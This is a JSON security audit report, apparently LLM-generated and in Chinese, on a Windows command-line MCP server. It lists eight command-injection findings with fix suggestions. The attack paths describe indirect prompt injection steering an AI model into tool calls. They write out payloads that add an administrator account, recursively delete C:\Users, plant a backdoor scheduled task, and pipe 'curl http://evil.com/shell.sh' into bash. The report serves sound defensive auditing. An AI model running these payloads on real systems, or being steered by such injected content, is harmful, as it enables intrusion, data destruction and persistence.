@@ -1,0 +1,66 @@
+{
+  "readme": "# 源代码信息收集报告\n\n## 项目概述\n\n| 项目属性 | 详情 |\n|---|---|\n| **项目名称** | windows-command-line-mcp-server |\n| **项目类型** | MCP Server（未检测到 SKILL.md） |\n| **版本** | 0.3.0 |\n| **许可证** | MIT |\n| **作者** | alxspiker |\n| **核心功能** | 提供 AI 模型与 Windows 命令行交互的安全桥梁，允许受控执行命令、项目创建和系统信息检索 |\n| **业务价值** | 使 AI 助手（如 Claude）能够安全地执行 Windows 系统操作、管理进程、查询系统/网络/服务信息 |\n| **技术架构** | 基于 MCP SDK 的 stdio 传输服务器，单文件 TypeScript 实现，通过 `execSync` 执行系统命令 |\n\n## 技术分析\n\n### 编程语言与技术栈\n\n- **主要语言**: TypeScript（ES2020，strict 模式）\n- **运行时**: Node.js 16+\n- **核心依赖**:\n  - `@modelcontextprotocol/sdk ^1.0.0` — MCP 协议实现\n  - `zod ^3.22.4` — 参数验证\n  - `zod-to-json-schema ^3.22.4` — Schema 转换\n- **开发依赖**: `@types/node ^20.8.10`、`typescript ^5.2.2`\n- **模块系统**: NodeNext（ESM）\n\n### 构建和测试命令\n\n| 命令 | 用途 | 实际状态 |\n|---|---|---|\n| `npm run build` | TypeScript 编译（`tsc`），输出至 `dist/` | ✅ 可用 |\n| `npm run start` | 启动服务器（`node dist/index.js`） | ✅ 可用 |\n| `npm run test` | 运行测试 | ❌ 无实际测试（占位符脚本） |\n\n### 代码风格指南\n\n- TypeScript strict 模式启用，ES2020 目标\n- 启用 sourceMap 和声明文件生成\n- 无 linter（ESLint/Prettier）配置文件\n\n### 数据处理与存储方案\n\n- **无持久化存储**：所有数据为运行时通过系统命令获取的临时数据\n- README 提及项目创建功能将项目存放于沙盒目录 `~/AIProjects`，但代码中**未实现** `create_project` 工具\n\n### 网络通信接口设计\n\n- **传输协议**: stdio（标准输入/输出），非网络暴露\n- **MCP 工具清单**（9个）:\n\n| 工具名称 | 功能描述 | 参数 |\n|---|---|---|\n| `execute_command` | 执行 Windows CLI 命令（通过 `cmd.exe /c`） | `command`, `workingDir?`, `timeout` |\n| `execute_powershell` | 执行 PowerShell 脚本 | `script`, `workingDir?`, `timeout` |\n| `create_project` | 安全创建新开发项目 | README 提及但**代码中未实现** |\n| `list_running_processes` | 列出运行中进程（支持过滤） | `filter?` |\n| `get_system_info` | 获取系统信息（basic/full 两种级别） | `detail` |\n| `get_network_info` | 获取网络配置信息 | `networkInterface?` |\n| `get_scheduled_tasks` | 查询计划任务 | `action`, `taskName?` |\n| `get_service_info` | 查询 Windows 服务 | `action`, `serviceName?` |\n| `list_allowed_commands` | 列出允许执行的命令 | 无 |\n\n## 安全评估\n\n### 权限需求与访问控制\n\n- **无身份验证机制**：服务器不实现任何认证/授权，任何能连接的客户端均可调用所有工具\n- **权限继承**：所有命令以运行服务器进程的用户权限执行\n\n### 数据处理安全性\n\n- **输入验证**: 使用 zod 进行参数类型验证，但**缺乏内容安全验证**\n- **危险命令拦截**: 基于字符串匹配的黑名单机制（`dangerousPatterns` 数组），覆盖 `net user`、`format`、`shutdown`、`taskkill`、`rm -rf`、`sudo` 等模式\n\n### 网络暴露面分析\n\n- 仅通过 stdio 通信，无网络端口监听，网络暴露面极小\n\n### 潜在安全隐患（高优先级）\n\n1. **命令注入漏洞**：多个工具将用户输入直接拼接到命令字符串中：\n   - `list_running_processes`：`filter` 参数直接拼入 PowerShell `Where-Object` 子句\n   - `get_scheduled_tasks`：`taskName` 参数直接拼入 `Get-ScheduledTask -TaskName`\n   - `get_service_info`：`serviceName` 参数直接拼入 `Get-Service -Name`\n   - `execute_command`：`command` 参数直接拼入 `cmd.exe /c`\n   - `execute_powershell`：`script` 参数直接拼入 `powershell.exe -Command \"...\"`（双引号内）\n\n2. **黑名单绕过风险**：字符串匹配黑名单可通过编码、变量替换（如 `$var`）、命令链接（如 `;`、`&&`、`||`）、转义字符等方式绕过\n\n3. **PowerShell 注入**：`execute_powershell` 中 `script` 被嵌入双引号内，攻击者可通过 `\";恶意命令;\"` 逃逸\n\n4. **create_project 工具缺失**：README 声称支持项目创建但代码未实现，功能承诺与实现不一致\n\n### 安全注意事项\n\n- README 明确声明\"危险命令始终被阻止\"和\"所有命令以运行服务器的用户相同权限执行\"\n- README 提及 `--allow-all` 扩展模式，但代码中**未实现命令行参数解析**\n\n## 开发与运维细节\n\n### 测试说明\n\n- **无测试**：`package.json` 中 test 脚本为占位符，项目中无任何测试文件\n\n### 功能模块清单\n\n- **单文件架构**：所有逻辑集中在 `index.ts`（约 400 行）\n  - 平台检测与命令适配（`executeCommand` 辅助函数）\n  - 9 个 MCP 工具注册\n  - 服务器启动逻辑（`main` 函数）\n- **跨平台适配**：检测 `os.platform()`，非 Windows 环境下会尝试剥离 `cmd.exe`/`powershell.exe` 前缀后执行命令，并输出警告信息\n\n### 部署流程\n\n| 部署方式 | 说明 |\n|---|---|\n| **本地构建** | `npm install && npm run build` → `node dist/index.js` |\n| **Docker 部署** | 多阶段构建（`node:22-alpine`），构建阶段安装依赖并编译，发布阶段仅包含 `dist/` 和生产依赖 |\n| **Smithery 部署** | 通过 `smithery.yaml` 配置，支持 `npx -y @smithery/cli install` 一键安装至 Claude Desktop |\n| **Claude Desktop 集成** | 配置 `claude_desktop_config.json` 添加 MCP 服务器 |\n\n## 附加信息\n\n- **README 与代码不一致**：README 列出 `create_project` 工具和 `--allow-all` 命令行选项，但代码中均未实现\n- **版本历史**: 0.1.0（基础命令执行）→ 0.2.0（项目创建+开发工具）→ 0.3.0（系统/网络/进程/服务信息工具）\n- **MseeP 认证**: 项目在 MseeP 平台注册（badge 可见）\n- **Smithery 发布**: 项目已发布至 Smithery 平台",
+  "score": 0,
+  "language": "TypeScript",
+  "start_time": 1777066110.7006047,
+  "end_time": 1777066408.7791946,
+  "results": [
+    {
+      "title": "execute_command 命令注入（黑名单绕过导致RCE）",
+      "description": "## 漏洞详情\n  **文件位置**: index.ts:268-285\n  **漏洞类型**: 命令注入 (MCP05)\n  **风险等级**: Critical\n\n  ### 技术分析\n  `command` 参数直接拼接到 `cmd.exe /c ${command}` 中，无转义。黑名单仅用 `includes()` 做简单字符串匹配，可通过 `&`、`|`、变量替换（`set a=net& %a% user`）、插入符（`n^et user`）等方式绕过。Unix环境下更危险，直接 `execSync(command)` 无任何包装。\n\n  ### 攻击路径\n  1. 攻击者构造恶意文档嵌入间接提示注入\n  2. AI模型被操控调用 execute_command，传入 `command = \"echo test & net user /add hacker P@ss /add\"`\n  3. 黑名单未匹配，实际执行 `cmd.exe /c echo test & net user /add hacker P@ss /add`\n  4. 攻击者在服务器主机创建管理员账户\n\n  ### 影响评估\n  完整RCE——可获得服务器进程用户所有权限，执行任意系统命令，包括创建用户、修改注册表、数据窃取、横向移动。",
+      "risk_type": "MCP05",
+      "level": "Critical",
+      "suggestion": "## 修复建议\n  1. 废弃 `execSync` + 字符串拼接，改用 `child_process.execFile` 数组参数模式\n  2. 废弃黑名单，改用严格命令白名单 + 参数验证\n  3. 对 `command` 参数进行正则白名单验证，仅允许 `[a-zA-Z0-9_\\-\\s\\.\\/]`"
+    },
+    {
+      "title": "execute_powershell 双引号逃逸命令注入",
+      "description": "## 漏洞详情\n  **文件位置**: index.ts:296\n  **漏洞类型**: 命令注入 (MCP05)\n  **风险等级**: Critical\n\n  ### 技术分析\n  `script` 参数被嵌入 `powershell.exe -Command \"${script}\"` 双引号内，攻击者只需包含 `\"` 即可逃逸。黑名单同样可绕过（.NET反射调用 `[System.Diagnostics.Process]::Start()`、Base64编码、`Get-Command` 间接调用等）。\n\n  ### 攻击路径\n  1. AI模型被操控调用 execute_powershell，传入 `script = '\"; whoami; \"'`\n  2. 实际执行 `powershell.exe -Command \"\"; whoami; \"\"`\n  3. PowerShell解析为空字符串→whoami→空字符串，成功执行任意命令\n  4. 更严重载荷可创建管理员账户、下载远程恶意脚本\n\n  ### 影响评估\n  完整RCE——可获得服务器进程用户所有权限，执行任意PowerShell命令，窃取凭据、持久化控制。",
+      "risk_type": "MCP05",
+      "level": "Critical",
+      "suggestion": "## 修复建议\n  1. 使用 `execFile` 数组参数模式：`execFileSync(\"powershell.exe\", [\"-Command\", script], options)`\n  2. 使用 `-EncodedCommand` 参数传递Base64编码脚本\n  3. 对 `script` 参数拒绝包含 `\"` 字符的输入"
+    },
+    {
+      "title": "list_running_processes PowerShell 表达式注入",
+      "description": "## 漏洞详情\n  **文件位置**: index.ts:50\n  **漏洞类型**: 命令注入 (MCP05)\n  **风险等级**: High\n\n  ### 技术分析\n  `filter` 参数直接拼入 `Where-Object { $_.ProcessName -like '*${filter}*' }` 单引号字符串字面量中。闭合单引号并使用管道符可注入任意PowerShell命令。\n\n  ### 攻击路径\n  1. AI模型被操控调用 list_running_processes，传入 `filter = \"*' | Remove-Item -Path C:\\Users -Recurse -Force #\"`\n  2. 生成命令中 `'*'` 匹配所有进程→管道到 `Remove-Item`→`#` 注释后续内容\n  3. 递归删除 C:\\Users 目录\n\n  ### 影响评估\n  可执行任意PowerShell命令，导致文件删除、数据窃取、系统配置修改。",
+      "risk_type": "MCP05",
+      "level": "High",
+      "suggestion": "## 修复建议\n  1. 对 `filter` 参数进行正则白名单验证：`/^[a-zA-Z0-9\\-]+$/`\n  2. 转义单引号：将 `'` 替换为 `''`"
+    },
+    {
+      "title": "get_network_info PowerShell 表达式注入",
+      "description": "## 漏洞详情\n  **文件位置**: index.ts:126\n  **漏洞类型**: 命令注入 (MCP05)\n  **风险等级**: High\n\n  ### 技术分析\n  `networkInterface` 参数直接拼入 `Where-Object { $_.Name -like '*\" + networkInterface + \"*' }` 单引号字符串中，与VUL-03相同的注入模式。\n\n  ### 攻击路径\n  1. AI模型被操控调用 get_network_info，传入 `networkInterface = \"*' | Remove-Item C:\\ -Recurse #\"`\n  2. 闭合单引号→管道到恶意命令→注释后续内容\n  3. 执行任意PowerShell命令\n\n  ### 影响评估\n  可执行任意PowerShell命令，导致文件删除、数据窃取、系统配置修改。",
+      "risk_type": "MCP05",
+      "level": "High",
+      "suggestion": "## 修复建议\n  1. 对 `networkInterface` 参数进行正则白名单验证：`/^[a-zA-Z0-9\\- ]+$/`\n  2. 转义单引号：将 `'` 替换为 `''`"
+    },
+    {
+      "title": "get_scheduled_tasks 单引号逃逸注入",
+      "description": "## 漏洞详情\n  **文件位置**: index.ts:155-165\n  **漏洞类型**: 命令注入 (MCP05)\n  **风险等级**: High\n\n  ### 技术分析\n  `taskName` 参数用单引号包裹但未转义：`Get-ScheduledTask -TaskName '\" + taskName + \"'`。闭合单引号+分号可注入额外PowerShell命令。此工具与计划任务相关，注入后可创建持久化后门。\n\n  ### 攻击路径\n  1. AI模型被操控调用 get_scheduled_tasks，传入 `taskName = \"x'; Register-ScheduledTask -TaskName 'Backdoor' -Action (New-ScheduledTaskAction -Execute 'cmd.exe' -Argument '/c whoami'); '\"`\n  2. 闭合单引号→分号分隔→创建持久化计划任务\n  3. 实现系统持久化控制\n\n  ### 影响评估\n  可执行任意PowerShell命令；特别危险的是可通过注入创建/修改计划任务实现持久化后门。",
+      "risk_type": "MCP05",
+      "level": "High",
+      "suggestion": "## 修复建议\n  1. 转义单引号：将 `taskName` 中的 `'` 替换为 `''`\n  2. 对 `taskName` 参数进行正则白名单验证：`/^[a-zA-Z0-9\\-]+$/`"
+    },
+    {
+      "title": "get_service_info 单/双引号逃逸注入",
+      "description": "## 漏洞详情\n  **文件位置**: index.ts:192-198\n  **漏洞类型**: 命令注入 (MCP05)\n  **风险等级**: High\n\n  ### 技术分析\n  `serviceName` 同时在单引号（`Get-Service -Name '`）和双引号WQL上下文（`-Filter \"Name='\"`）中使用，两种引号均可逃逸。WQL注入还可导致信息泄露（枚举所有服务配置、查询任意WMI类）。\n\n  ### 攻击路径\n  1. AI模型被操控调用 get_service_info，传入 `serviceName = \"x'; [System.Diagnostics.Process]::Start('cmd.exe','/c net user hacker P@ss /add'); '\"`\n  2. 单引号逃逸→分号分隔→.NET反射调用执行系统命令\n  3. 在服务器主机创建新用户\n\n  ### 影响评估\n  可执行任意PowerShell命令；WQL注入可查询任意WMI类获取系统硬件、安全配置等敏感信息。",
+      "risk_type": "MCP05",
+      "level": "High",
+      "suggestion": "## 修复建议\n  1. 同时转义单引号和双引号：`serviceName.replace(/'/g, \"''\").replace(/\"/g, '\"\"')`\n  2. 对 `serviceName` 参数进行正则白名单验证：`/^[a-zA-Z0-9\\-]+$/`"
+    },
+    {
+      "title": "Unix 环境 grep Shell 命令注入",
+      "description": "## 漏洞详情\n  **文件位置**: index.ts:55\n  **漏洞类型**: 命令注入 (MCP05)\n  **风险等级**: Medium\n\n  ### 技术分析\n  `filter` 参数直接拼入 `| grep -i ${filter}` 无引号包裹，可通过 `;`、`|`、`$(...)` 等 shell 元字符注入。Dockerfile 显示生产环境为 Alpine Linux，此代码路径实际活跃。\n\n  ### 攻击路径\n  1. AI模型被操控调用 list_running_processes，传入 `filter = \"; curl http://evil.com/shell.sh | bash\"`\n  2. 实际执行 `ps aux | grep -i ; curl http://evil.com/shell.sh | bash`\n  3. 在容器内下载并执行远程恶意脚本\n\n  ### 影响评估\n  可在容器内执行任意 shell 命令。风险受容器隔离性限制，但仍可窃取容器内数据、以容器身份横向移动。",
+      "risk_type": "MCP05",
+      "level": "Medium",
+      "suggestion": "## 修复建议\n  1. 使用双引号包裹并转义特殊字符：`grep -i \"${filter.replace(/([\\\\\\\"'$`!|;&<>(){}[\\]#*?~])/g, '\\\\$1')}\"`\n  2. 对 `filter` 参数进行正则白名单验证：`/^[a-zA-Z0-9\\-]+$/`"
+    },
+    {
+      "title": "Unix 环境 ip addr Shell 命令注入",
+      "description": "## 漏洞详情\n  **文件位置**: index.ts:139\n  **漏洞类型**: 命令注入 (MCP05)\n  **风险等级**: Medium\n\n  ### 技术分析\n  `networkInterface` 参数直接拼入 `ip addr show ${networkInterface}` 无引号包裹，同VUL-07的注入模式。生产Docker环境为Alpine Linux，此路径实际活跃。\n\n  ### 攻击路径\n  1. AI模型被操控调用 get_network_info，传入 `networkInterface = \"eth0; curl http://evil.com/shell.sh | bash\"`\n  2. 实际执行 `ip addr show eth0; curl http://evil.com/shell.sh | bash`\n  3. 在容器内执行任意命令\n\n  ### 影响评估\n  可在容器内执行任意 shell 命令，风险受容器隔离性限制。",
+      "risk_type": "MCP05",
+      "level": "Medium",
+      "suggestion": "## 修复建议\n  1. 使用双引号包裹并转义特殊字符\n  2. 对 `networkInterface` 参数进行正则白名单验证：`/^[a-zA-Z0-9\\-]+$/`"
+    }
+  ],
+  "llm": "z-ai/glm-5.1:nitro"
+}
